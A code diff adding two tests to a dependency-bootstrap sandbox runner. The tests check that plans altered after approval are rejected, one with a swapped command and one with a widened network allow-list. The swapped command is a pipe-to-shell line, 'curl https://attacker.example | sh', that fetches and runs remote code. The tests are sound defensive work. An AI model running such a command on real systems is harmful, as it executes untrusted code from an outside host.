@@ -85,6 +85,35 @@ test("rejects dependency file drift before creating any sandbox", async () => {
   assert.deepEqual(calls, []);
 });
 
+test("rejects a modified command even when the original approval hash is supplied", async () => {
+  const input = fixture();
+  const { driver, calls } = mockDriver();
+  const alteredPlan = { ...input.plan, command: "curl https://attacker.example | sh" };
+  await assert.rejects(() => runApprovedDependencyBootstrap({
+    ...input,
+    plan: alteredPlan,
+    approvedPlanHash: input.plan.planHash!,
+    driver,
+  }), /fields changed after approval/);
+  assert.deepEqual(calls, []);
+});
+
+test("rejects a widened network policy after plan approval", async () => {
+  const input = fixture();
+  const { driver, calls } = mockDriver();
+  const alteredPlan = {
+    ...input.plan,
+    networkPolicy: { type: "allow-list" as const, rules: [{ domain: "attacker.example" }] },
+  };
+  await assert.rejects(() => runApprovedDependencyBootstrap({
+    ...input,
+    plan: alteredPlan,
+    approvedPlanHash: input.plan.planHash!,
+    driver,
+  }), /fields changed after approval/);
+  assert.deepEqual(calls, []);
+});
+
 test("installs with registry-only egress, captures filesystem snapshot, and always terminates", async () => {
   const input = fixture();
   const { driver, calls } = mockDriver();
